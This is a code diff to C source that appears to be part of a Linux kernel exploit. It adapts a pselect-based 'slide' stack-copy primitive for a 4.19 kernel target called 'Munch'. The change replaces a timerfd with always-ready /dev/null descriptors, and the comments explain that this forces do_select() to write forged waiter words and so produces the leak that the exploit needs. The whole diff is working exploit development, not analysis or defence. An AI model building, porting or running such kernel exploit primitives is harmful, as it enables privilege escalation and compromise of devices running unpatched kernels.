@@ -156,13 +156,22 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   }
 }
 
-void open_slide_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd) {
+void open_slide_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int ready_fd) {
+  /*
+   * MUNCH res-race: every fd referenced by any set must be ALWAYS-READY so
+   * do_select() paints res_in/res_out/res_ex with the request bit patterns
+   * (= the forged waiter words). /dev/null O_RDWR polls readable+ writable
+   * forever. The donor used an unarmed timerfd here — never ready — which
+   * is why its pselect-slide variant was dead code (it leaks via TCP).
+   * Munch has no TCP route (small 4.19 tcp_zerocopy_receive uapi), so this
+   * pselect path IS the leak; it must use ready fds.
+   */
   for (int fd = 0; fd < SLIDE_PSELECT_NFDS; fd++) {
     if (FD_ISSET(fd, in) || FD_ISSET(fd, out) || FD_ISSET(fd, ex)) {
-      dup2(read_fd, fd);
+      dup2(ready_fd, fd);
     }
   }
-  dup2(read_fd, SLIDE_PSELECT_NFDS - 1);
+  dup2(ready_fd, SLIDE_PSELECT_NFDS - 1);
   FD_SET(SLIDE_PSELECT_NFDS - 1, ex);
 }
 
@@ -216,16 +225,17 @@ void slide_pselect_stack_copy(void) {
 
   int pipefd[2] = {-1, -1};
   SYSCHK(pipe(pipefd));
-  int block_fd = (int)syscall(SYS_timerfd_create, CLOCK_MONOTONIC, 0);
+  /* Always-ready source: /dev/null O_RDWR polls readable AND writable. */
+  int block_fd = open("/dev/null", O_RDWR | O_CLOEXEC);
   if (block_fd < 0) {
-    pr_warning("slide timerfd_create failed errno=%d; using pipe read end\n",
+    pr_warning("slide /dev/null open failed errno=%d; using pipe write end\n",
                errno);
-    block_fd = pipefd[0];
+    block_fd = pipefd[1];
   }
   int high_read = fcntl(block_fd, F_DUPFD, SLIDE_PSELECT_NFDS + 16);
   if (high_read < 0) {
     pr_error("slide pselect F_DUPFD read errno=%d\n", errno);
-    if (block_fd != pipefd[0]) {
+    if (block_fd != pipefd[1]) {
       close(block_fd);
     }
     close(pipefd[0]);
@@ -310,7 +320,7 @@ void slide_pselect_stack_copy(void) {
     close(stall_fd);
   }
   close(high_read);
-  if (block_fd != pipefd[0]) {
+  if (block_fd != pipefd[1]) {
     close(block_fd);
   }
   close(pipefd[0]);
